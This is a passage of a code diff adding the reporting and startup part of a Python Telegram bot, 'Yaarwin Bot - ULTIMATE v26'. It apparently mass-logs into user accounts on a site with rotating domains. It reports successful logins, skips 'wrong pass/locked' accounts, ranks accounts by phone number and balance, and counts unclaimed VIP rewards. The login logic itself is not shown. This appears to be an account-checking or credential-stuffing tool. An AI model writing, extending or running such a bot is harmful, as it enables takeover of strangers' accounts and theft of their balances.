+                    "❌ Failed (Will retry next run): " + str(len(failed_list)) + "\n"
+                    "⏭️ Skipped (Wrong Pass/Locked): " + str(len(skipped_list)) + "\n"
+                    "🔄 Total Retries: " + str(retry_count) + "\n"
+                    "🌐 Domain Switches: " + str(domain_switches) + "\n"
+                    "═══════════════════════"
+                )
+                await update.message.reply_text(summary_msg)
+            except:
+                pass
+
+        gc.collect()
+
+    report = (
+        "╔═══════════════════════════════════╗\n"
+        "║      F I N A L   R E P O R T      ║\n"
+        "╚═══════════════════════════════════╝\n\n"
+        "🌐 Final Domain: " + get_current_domain() + "\n"
+        "📊 Total IDs: " + str(total) + "\n"
+        "⏭️ Skip Setting: " + str(skip_count) + "\n"
+        "🎯 Processed: " + str(processed_count) + "\n"
+        "✅ Success: " + str(len(success_list)) + "\n"
+        "❌ Failed (Will retry next run): " + str(len(failed_list)) + "\n"
+        "⏭️ Skipped (Wrong Pass/Locked): " + str(len(skipped_list)) + "\n"
+        "🔄 Total Retries: " + str(retry_count) + "\n"
+        "🌐 Domain Switches: " + str(domain_switches) + "\n\n"
+    )
+
+    if success_list:
+        sorted_success = sort_by_balance(success_list)
+        report += "💰 TOP BALANCES:\n"
+        for i, s in enumerate(sorted_success[:10]):
+            report += str(i+1) + ". " + s["phone"] + " → " + s["balance"] + "\n"
+
+        vip_reward_count = 0
+        for s in success_list:
+            if s.get("vip_level_up_rewards"):
+                for reward in s["vip_level_up_rewards"]:
+                    if reward.get("status") == "Receive":
+                        vip_reward_count += 1
+
+        if vip_reward_count > 0:
+            report += "\n🎁 Total VIP Receive Rewards: " + str(vip_reward_count) + "\n"
+
+    if failed_list:
+        report += "\n❌ Failed: " + str(len(failed_list))
+
+    report += "\n\n📊 /balance /firstdeposit /vip /nobalance"
+
+    await update.message.reply_text(report)
+
+
+async def error_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    try:
+        if update and update.effective_message:
+            await update.message.reply_text("❌ Error: " + str(context.error)[:100])
+    except:
+        pass
+
+
+def main():
+    print("🚀 Starting Yaarwin Bot - ULTIMATE v26...")
+    print("   ✅ Chrome Refresh Mode (No data delete)")
+    print("   ✅ Instant Skip: Wrong pass/Locked")
+    print("   ✅ Payment Removed (Fast)")
+    print("   ✅ Date Filter: /success today, /balance today, etc.")
+    print("   ✅ Auto Domain Switch")
+    print("   ✅ Official domains: yaarwin.click, .club, .net, .org, .sbs, .xyz")
+
+    working = find_working_domain()
+    print("   ✅ Working domain: " + working)
+
+    app = Application.builder().token(BOT_TOKEN).build()
+
+    app.add_handler(CommandHandler("start", start_cmd))
+    app.add_handler(CommandHandler("setfirebase", setfirebase_cmd))
+    app.add_handler(CommandHandler("setskip", setskip_cmd))
+    app.add_handler(CommandHandler("login", login_cmd))
+    app.add_handler(CommandHandler("stop", stop_cmd))
+    app.add_handler(CommandHandler("status", status_cmd))
+    app.add_handler(CommandHandler("success", success_cmd))
+    app.add_handler(CommandHandler("balance", balance_cmd))
+    app.add_handler(CommandHandler("firstdeposit", firstdeposit_cmd))
+    app.add_handler(CommandHandler("vip", vip_cmd))
+    app.add_handler(CommandHandler("nobalance", nobalance_cmd))
+    app.add_handler(CommandHandler("clearsuccess", clearsuccess_cmd))
+    app.add_error_handler(error_handler)
+
+    print("✅ Ready! Use /start for commands.")
+    app.run_polling(allowed_updates=Update.ALL_TYPES)
+
+
+if __name__ == "__main__":
+    main()
